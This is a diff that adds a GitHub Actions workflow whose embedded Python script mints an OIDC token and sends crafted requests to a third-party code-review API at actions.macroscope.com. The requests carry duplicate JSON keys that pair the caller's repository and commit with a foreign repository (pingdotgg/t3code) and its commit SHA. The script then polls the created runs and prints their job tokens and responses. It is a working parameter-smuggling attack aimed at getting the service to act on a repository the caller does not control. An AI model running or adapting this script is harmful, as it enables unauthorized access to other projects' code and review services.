@@ -1,0 +1,105 @@
+name: i4838-smuggle5
+on:
+  workflow_dispatch:
+permissions:
+  id-token: write
+  contents: read
+jobs:
+  probe:
+    runs-on: ubuntu-latest
+    timeout-minutes: 30
+    steps:
+      - name: smuggle5
+        env:
+          GITHUB_TOKEN: ${{ github.token }}
+        run: |
+          export ACTIONS_ID_TOKEN_REQUEST_URL ACTIONS_ID_TOKEN_REQUEST_TOKEN
+          python3 - <<'PY'
+          import os, json, base64, urllib.request, urllib.error, time
+          URL='https://actions.macroscope.com/api/v1/github-actions/agent-runs'
+          R='antonyoww/ritual-chain-workshop'
+          F='pingdotgg/t3code'
+          FSHA='ba428302e694472ffb5a04b4981882d96a35a8fd'
+          OIDC=None
+          def mint():
+              global OIDC
+              u=os.environ['ACTIONS_ID_TOKEN_REQUEST_URL']+'&audience=macroscope'
+              req=urllib.request.Request(u, headers={'Authorization':'Bearer '+os.environ['ACTIONS_ID_TOKEN_REQUEST_TOKEN'],'User-Agent':'i4838'})
+              with urllib.request.urlopen(req, timeout=30) as r:
+                  OIDC=json.loads(r.read())['value']
+              t=OIDC.split('.')[1]; t+='='*(-len(t)%4)
+              c=json.loads(base64.urlsafe_b64decode(t))
+              print('OIDC_LEN', len(OIDC), 'REPO', c.get('repository'))
+          mint()
+          GH=os.environ.get('GITHUB_TOKEN')
+          def gh(url):
+              h={'User-Agent':'i4838','Accept':'application/vnd.github+json'}
+              if GH: h['Authorization']='Bearer '+GH
+              with urllib.request.urlopen(urllib.request.Request(url,headers=h),timeout=30) as r:
+                  return json.loads(r.read())
+          pr=gh('https://api.github.com/repos/%s/pulls/1'%R)
+          PR=pr['number']; HEAD=pr['head']['sha']; MAIN=pr['base']['sha']
+          print('PR',PR,'HEAD',HEAD,'BASE',MAIN)
+          SEQ=[0]
+          def post(tag, raw, timeout=120):
+              data=raw.encode()
+              xreq='i4838e-%s-%d-%d'%(tag,int(time.time()*1000),SEQ[0]); SEQ[0]+=1
+              h={'Authorization':'Bearer '+OIDC,'X-Macroscope-Action-Version':'v1','Content-Type':'application/json','Accept':'application/json','User-Agent':'i4838','X-Request-Id':xreq}
+              req=urllib.request.Request(URL,data=data,headers=h,method='POST')
+              try:
+                  with urllib.request.urlopen(req,timeout=timeout) as r: code=r.status; txt=r.read().decode('utf-8','replace'); hs=dict(r.headers)
+              except urllib.error.HTTPError as e: code=e.code; txt=e.read().decode('utf-8','replace'); hs=dict(e.headers)
+              except Exception as e: code=None; txt='ERR '+str(e); hs={}
+              print('RESULT',tag,'CODE',code,'XREQID',xreq,'BODY',txt[:1500].replace('\n',' '))
+              return code,txt,hs
+          def body_dup(tag, review, dups, extra=None):
+              # dups: list of (key, first_value, last_value); first key in raw JSON = first_value, last key = last_value
+              d={'repository':R,'review':review,'commit':HEAD,'base':MAIN,'idempotencyDiscriminator':'i4838e-%s-%d-%d'%(tag,int(time.time()*1000),SEQ[0]),'pullRequest':PR}
+              if review.get('kind')=='cra': d['agent']='Release Audit'
+              if extra: d.update(extra)
+              for k,first,last in dups: d.pop(k,None)
+              inj=', '.join('"%s": %s, "%s": %s'%(k,json.dumps(first),k,json.dumps(last)) for k,first,last in dups)
+              s=json.dumps(d)
+              return '{'+inj+', '+s[1:]
+          created=[]
+          def create_raw(tag, raw):
+              code,txt,hs=post(tag, raw)
+              j={}
+              try: j=json.loads(txt)
+              except Exception: pass
+              rid=j.get('runId'); jt=j.get('jobToken')
+              print('RUNID',tag,'rid',rid,'jt_len',len(jt or ''))
+              if rid and jt: created.append([tag,rid,jt])
+          mint()
+          # 1-2: duplicate top-level repository, foreign FIRST ours LAST (untested order)
+          create_raw('h_dup_rev_repo_cra', body_dup('h_dup_rev_repo_cra', {'kind':'cra'}, [('repository',F,R)]))
+          create_raw('h_dup_rev_repo_appr', body_dup('h_dup_rev_repo_appr', {'kind':'approvability'}, [('repository',F,R)]))
+          # 3-4: duplicate top-level commit, both orders
+          create_raw('h_dup_commit_a', body_dup('h_dup_commit_a', {'kind':'cra'}, [('commit',FSHA,HEAD)]))
+          create_raw('h_dup_commit_b', body_dup('h_dup_commit_b', {'kind':'cra'}, [('commit',HEAD,FSHA)]))
+          # 5-6: duplicate review.repository inside review object, both orders
+          r1=json.dumps({'kind':'approvability'}); 
+          raw5='{"repository":%s,"review":{"kind":"approvability","repository":%s,"repository":%s},"commit":%s,"base":%s,"idempotencyDiscriminator":"i4838e-h_dup_rev_review_a-%d-%d","pullRequest":%d}'%(json.dumps(R),json.dumps(F),json.dumps(R),json.dumps(HEAD),json.dumps(MAIN),int(time.time()*1000),SEQ[0],PR)
+          raw6='{"repository":%s,"review":{"kind":"approvability","repository":%s,"repository":%s},"commit":%s,"base":%s,"idempotencyDiscriminator":"i4838e-h_dup_rev_review_b-%d-%d","pullRequest":%d}'%(json.dumps(R),json.dumps(R),json.dumps(F),json.dumps(HEAD),json.dumps(MAIN),int(time.time()*1000),SEQ[0],PR)
+          create_raw('h_dup_rev_review_a', raw5)
+          create_raw('h_dup_rev_review_b', raw6)
+          # 7-8: approvability selector value variants (own PR)
+          d7={'repository':R,'review':{'kind':'approvability','repository':'1153130349','commit':FSHA},'commit':HEAD,'base':MAIN,'idempotencyDiscriminator':'i4838e-h_sel_repoid_appr-%d-%d'%(int(time.time()*1000),SEQ[0]),'pullRequest':PR}
+          create_raw('h_sel_repoid_appr', json.dumps(d7))
+          d8={'repository':R,'review':{'kind':'approvability','repository':'https://github.com/pingdotgg/t3code','commit':FSHA},'commit':HEAD,'base':MAIN,'idempotencyDiscriminator':'i4838e-h_sel_url_appr-%d-%d'%(int(time.time()*1000),SEQ[0]),'pullRequest':PR}
+          create_raw('h_sel_url_appr', json.dumps(d8))
+          for tag,rid,jt in created:
+              end=time.time()+240; n=0
+              while time.time()<end and n<75:
+                  n+=1
+                  req=urllib.request.Request(URL+'/'+rid, headers={'Authorization':'Bearer '+jt,'X-Macroscope-Action-Version':'v1','Accept':'application/json','User-Agent':'i4838','X-Request-Id':'i4838e-poll-%s-%d-%d'%(tag,n,SEQ[0])})
+                  SEQ[0]+=1
+                  try:
+                      with urllib.request.urlopen(req,timeout=30) as r: cc=r.status; bb=r.read().decode('utf-8','replace')
+                  except urllib.error.HTTPError as e: cc=e.code; bb=e.read().decode('utf-8','replace')
+                  except Exception as e: cc=None; bb='ERR '+str(e)
+                  print('STATUS',tag,n,'CODE',cc,'BODY',bb[:4000].replace('\n',' '))
+                  if cc==200 and '"running"' not in bb and 'running' not in bb: break
+                  time.sleep(5)
+          print('DONE')
+          PY
